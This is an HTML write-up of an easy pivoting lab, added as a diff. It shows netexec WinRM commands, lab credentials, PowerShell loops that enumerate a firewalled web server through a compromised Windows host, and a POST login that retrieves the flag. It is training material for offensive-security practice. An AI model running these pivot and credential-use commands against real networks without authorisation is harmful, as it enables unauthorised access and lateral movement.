@@ -1,0 +1,205 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>PivotSmarter: WinRM foothold as network pivot to reach a firewalled web app</title>
+  <meta name="description" content="A HackSmarterLabs pivoting lab: your attack machine cannot reach port 80 on the web server, but you have credentials for a Windows Server that can. Use WinRM to run PowerShell HTTP requests through the Windows Server as a pivot, enumerate the web app, and log in to retrieve the flag.">
+  <link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Cormorant+Garamond:ital,wght@0,400;0,600;1,400&family=JetBrains+Mono:wght@400;500;600;700&family=Source+Sans+3:wght@400;500;600;700&display=swap">
+  <link rel="stylesheet" href="../assets/style.css">
+</head>
+<body>
+<header class="page-header">
+  <span class="ph-title">PivotSmarter</span>
+  <div class="ph-badges">
+    <span class="ph-badge ph-badge-outline">Easy</span>
+    <span class="ph-badge ph-badge-fill">Pivoting / Windows</span>
+  </div>
+</header>
+<div class="page">
+
+  <div class="eyebrow"><a href="../index.html">&larr; Writeups</a> &middot; HackSmarterLabs</div>
+  <h1>PivotSmarter: WinRM foothold as network pivot to reach a firewalled web app</h1>
+  <p class="dek">An assumed-breach pivoting lab with two machines: a Windows Server you can reach directly and a web server whose port 80 is blocked from your attack machine. The Windows Server has no SSH, its user has no admin rights, and the firewall blocks outbound pivoting tools. The solution is to skip the proxy entirely and treat the WinRM session itself as the pivot: enumerate and interact with the web app by running PowerShell HTTP requests through the Windows Server's own network stack.</p>
+
+  <div class="meta-row">
+    <span class="pill">Lab: PivotSmarter (Easy)</span>
+    <span class="pill">Category: Pivoting / Windows</span>
+    <span class="pill">Tools: netexec, evil-winrm, PowerShell Invoke-WebRequest</span>
+    <span class="pill">Platform: Windows Server 2022 + Ubuntu Web Server</span>
+  </div>
+
+  <div class="brief">
+    <p><strong>The setup:</strong> Two machines. Windows Server at <code>10.1.30.162</code> with credentials <code>j.smith:HackSmarter123</code> and WinRM open. Web server at <code>10.1.26.35</code> running Apache on Ubuntu, with credentials <code>t.ramsbey:HackSmarter123321123</code>. The constraint is explicit: your attack machine cannot reach port 80 on the web server. The Windows Server can. Find the web app, log in, and retrieve the flag.</p>
+  </div>
+
+  <div class="attack-chain">
+    <div class="ac-label">Attack Chain</div>
+    <div class="ac-nodes">
+      <div class="ac-node">
+        <div class="ac-circle">1</div>
+        <div class="ac-title">WinRM Shell</div>
+        <div class="ac-sub">j.smith creds</div>
+      </div>
+      <div class="ac-node">
+        <div class="ac-circle">2</div>
+        <div class="ac-title">Pivot Recon</div>
+        <div class="ac-sub">verify web reach</div>
+      </div>
+      <div class="ac-node">
+        <div class="ac-circle">3</div>
+        <div class="ac-title">Web Enum</div>
+        <div class="ac-sub">find login.html</div>
+      </div>
+      <div class="ac-node">
+        <div class="ac-circle">4</div>
+        <div class="ac-title">POST Login</div>
+        <div class="ac-sub">t.ramsbey creds</div>
+      </div>
+      <div class="ac-node">
+        <div class="ac-circle">5</div>
+        <div class="ac-title">Flag</div>
+        <div class="ac-sub">auth.php response</div>
+      </div>
+    </div>
+  </div>
+
+  <section>
+    <h2 class="section-title">Background, In Plain Terms</h2>
+    <div class="skills">
+      <div class="skill">
+        <div class="skill-title">Network pivoting: what it means and when it matters</div>
+        <p>A pivot is a compromised host used to relay traffic between your attack machine and a target segment your machine cannot reach directly. This situation arises constantly in real engagements: network segmentation, host-based firewalls, and cloud security groups all create zones where some hosts can reach others but your attack machine cannot. Classic tool-based approaches include SSH local port forwarding (<code>ssh -L</code>), <code>netsh portproxy</code> on Windows, and reverse SOCKS proxies like chisel or ligolo-ng. All of these create a tunnel you can send arbitrary TCP through. But they share a requirement: you need to run a process that owns both sides of the connection. If you cannot do that (no SSH server, no admin rights, no way to run a listener), the tool-based approach stalls.</p>
+      </div>
+      <div class="skill">
+        <div class="skill-title">WinRM as a pivot channel</div>
+        <p>WinRM (Windows Remote Management) gives you a PowerShell session on a remote host. That session runs code on the remote machine, using that machine's network stack. If the remote machine can reach a target that your attack machine cannot, any network request you issue through the session uses the remote machine as an implicit relay. You are not setting up a proxy; the code itself executes on a machine that has the needed connectivity. <code>Invoke-WebRequest</code>, <code>Invoke-RestMethod</code>, .NET <code>WebClient</code>, and raw <code>System.Net.Sockets.TcpClient</code> all send their traffic from the Windows Server's IP, not yours. For HTTP-based targets, this is often simpler and more reliable than a full SOCKS tunnel.</p>
+      </div>
+      <div class="skill">
+        <div class="skill-title">Web application discovery from a blind pivot</div>
+        <p>When you cannot browse to a web server directly, you lose the ability to open a browser and read pages interactively. The workaround is systematic: use the pivot host to issue HTTP requests against a list of common paths, check status codes, and inspect response bodies for structure. A <code>404</code> means the path does not exist on the server; a <code>200</code> with a small response body is likely a real page (not the default Apache page, which is about 10KB); a <code>302</code> or <code>301</code> reveals a redirect target. PowerShell's <code>Invoke-WebRequest -UseBasicParsing</code> handles all of this cleanly and returns the full response body as a string you can search.</p>
+      </div>
+    </div>
+  </section>
+
+  <section>
+    <h2 class="section-title">Walkthrough</h2>
+    <div class="steps">
+
+      <div class="step">
+        <div class="step-num">1</div>
+        <div class="step-body">
+          <div class="step-title">Confirm the network constraint and pivot reachability</div>
+          <p>Start by verifying both sides of the problem. The attack machine cannot reach port 80 on the web server:</p>
+          <pre><code>curl -v http://10.1.26.35/ --connect-timeout 5
+# Response: connection timed out</code></pre>
+          <p>The Windows Server is reachable via WinRM and the credential authenticates:</p>
+          <pre><code>netexec winrm 10.1.30.162 -u j.smith -p 'HackSmarter123'
+# [+] EC2AMAZ-IIE0STR\j.smith:HackSmarter123 (Pwn3d!)</code></pre>
+          <p>Verify that the Windows Server itself can reach the web server on port 80:</p>
+          <pre><code>netexec winrm 10.1.30.162 -u j.smith -p 'HackSmarter123' -X "
+Test-NetConnection 10.1.26.35 -Port 80 | Select TcpTestSucceeded"</code></pre>
+          <p><code>TcpTestSucceeded: True</code>. The Windows Server has direct access to port 80. Any PowerShell command that makes an HTTP request will use the Windows Server's network path, not the attack machine's.</p>
+        </div>
+      </div>
+
+      <div class="step">
+        <div class="step-num">2</div>
+        <div class="step-body">
+          <div class="step-title">Assess pivot options and rule out admin-dependent approaches</div>
+          <p>Before settling on the PowerShell relay approach, it is worth ruling out the classic alternatives. Checking for SSH on the Windows Server:</p>
+          <pre><code>nc -zv 10.1.30.162 22
+# Connection refused</code></pre>
+          <p>Checking for admin rights needed for <code>netsh portproxy</code>:</p>
+          <pre><code>netexec winrm 10.1.30.162 -u j.smith -p 'HackSmarter123' -X "
+netsh interface portproxy add v4tov4 listenport=8080 \`
+  listenaddress=0.0.0.0 connectport=80 connectaddress=10.1.26.35"
+# The requested operation requires elevation (Run as administrator).</code></pre>
+          <p>j.smith is not in the Administrators group, SSH is not running, and there is no need to upload chisel or any other proxy tool. The PowerShell session itself is sufficient as a relay channel for HTTP.</p>
+        </div>
+      </div>
+
+      <div class="step">
+        <div class="step-num">3</div>
+        <div class="step-body">
+          <div class="step-title">Enumerate the web app through the pivot</div>
+          <p>The web server root returns the Apache2 Ubuntu default page (a known 10KB HTML file), which means the actual application lives at a different path. A quick scan of common paths via PowerShell loop finds two interesting responses:</p>
+          <pre><code>netexec winrm 10.1.30.162 -u j.smith -p 'HackSmarter123' -X "
+$paths = @('/login','/login.html','/auth.php','/admin','/index.html','/robots.txt')
+foreach ($path in $paths) {
+    try {
+        $r = Invoke-WebRequest -Uri ('http://10.1.26.35' + $path) `
+          -UseBasicParsing -ErrorAction Stop
+        Write-Output ($path + ' -> ' + $r.StatusCode + ' ' + $r.Content.Length + 'b')
+    } catch {
+        $code = $_.Exception.Response.StatusCode.value__
+        if ($code -and $code -ne 404) { Write-Output ($path + ' -> ' + $code) }
+    }
+}"</code></pre>
+          <p>Output:</p>
+          <pre><code>/.htaccess -> 403
+/login.html -> 200 423b
+/index.html -> 200 10671b
+/auth.php -> 200 0b</code></pre>
+          <p><code>/login.html</code> at 423 bytes is not the default page (which is 10,671 bytes). Reading its content confirms it is the application login form, posting to <code>/auth.php</code> with <code>username</code> and <code>password</code> fields.</p>
+        </div>
+      </div>
+
+      <div class="step">
+        <div class="step-num">4</div>
+        <div class="step-body">
+          <div class="step-title">POST login credentials and retrieve the flag</div>
+          <p>With the form action and field names known, submit the web server credentials via a PowerShell POST through the pivot:</p>
+          <pre><code>netexec winrm 10.1.30.162 -u j.smith -p 'HackSmarter123' -X "
+$body = 'username=t.ramsbey&password=HackSmarter123321123'
+$r = Invoke-WebRequest -Uri 'http://10.1.26.35/auth.php' `
+  -Method POST -Body $body -UseBasicParsing
+Write-Output $r.Content"</code></pre>
+          <p>The response is the flag page:</p>
+          <pre><code>&lt;h1&gt;Congratulations!&lt;/h1&gt;
+&lt;p&gt;You have successfully logged in.&lt;/p&gt;
+&lt;p&gt;The flag is: &lt;code&gt;[REDACTED]&lt;/code&gt;&lt;/p&gt;</code></pre>
+          <div class="notebook">
+            <span class="tag">The pivot is implicit</span>
+            <p>No port forwarding, no SOCKS proxy, no tool upload. The <code>Invoke-WebRequest</code> call executes on the Windows Server's PowerShell runtime, which sends its TCP connection from <code>10.1.30.162</code> to <code>10.1.26.35:80</code>. The WinRM channel (port 5985) carries the command and returns the output. The web server never sees the attack machine's IP.</p>
+          </div>
+        </div>
+      </div>
+
+    </div>
+  </section>
+
+  <section>
+    <h2 class="section-title">Key Takeaways</h2>
+    <div class="takeaways">
+      <div class="takeaway">
+        <div class="takeaway-num">1</div>
+        <div class="takeaway-body">
+          <div class="takeaway-title">Code execution on a pivot host is a proxy for that host's network access</div>
+          <p>When you have remote code execution on a machine, any network request that code makes uses the machine's routing, firewall rules, and IP address. This is not a novel observation, but it is easy to reach for a tunneling tool out of habit when the simplest solution is to let the pivot machine's runtime do the work directly. For HTTP targets, PowerShell's <code>Invoke-WebRequest</code> handles authentication, cookies, redirects, and response bodies without any additional setup.</p>
+        </div>
+      </div>
+      <div class="takeaway">
+        <div class="takeaway-num">2</div>
+        <div class="takeaway-body">
+          <div class="takeaway-title">Network segmentation is not a substitute for host-level controls</div>
+          <p>The web server is protected by network segmentation: attackers cannot reach it directly. But the Windows Server can. Any host inside the trusted network segment that is compromised becomes a bridge. Network segmentation must be paired with the assumption that one of the allowed sources will eventually be compromised, and the web app must still require strong authentication, rate limiting, and input validation as though it were exposed to the internet.</p>
+        </div>
+      </div>
+      <div class="takeaway">
+        <div class="takeaway-num">3</div>
+        <div class="takeaway-body">
+          <div class="takeaway-title">Default Apache pages are enumeration noise, not evidence of no app</div>
+          <p>A server returning the Apache2 default page at <code>/</code> does not mean there is nothing there: it means no virtual host was configured to respond to that request with the app. The app is almost always at a specific path or virtual host name, and a targeted wordlist scan will find it. The most useful signal is a response body size that differs from the default page size; a 200 at 423 bytes is immediately distinguishable from a 200 at 10,671 bytes without reading either page.</p>
+        </div>
+      </div>
+    </div>
+  </section>
+
+  <footer class="page-footer">
+    <p>HackSmarterLabs &middot; PivotSmarter &middot; Writeup by <a href="../index.html">kali-mx</a></p>
+  </footer>
+
+</div>
+</body>
+</html>
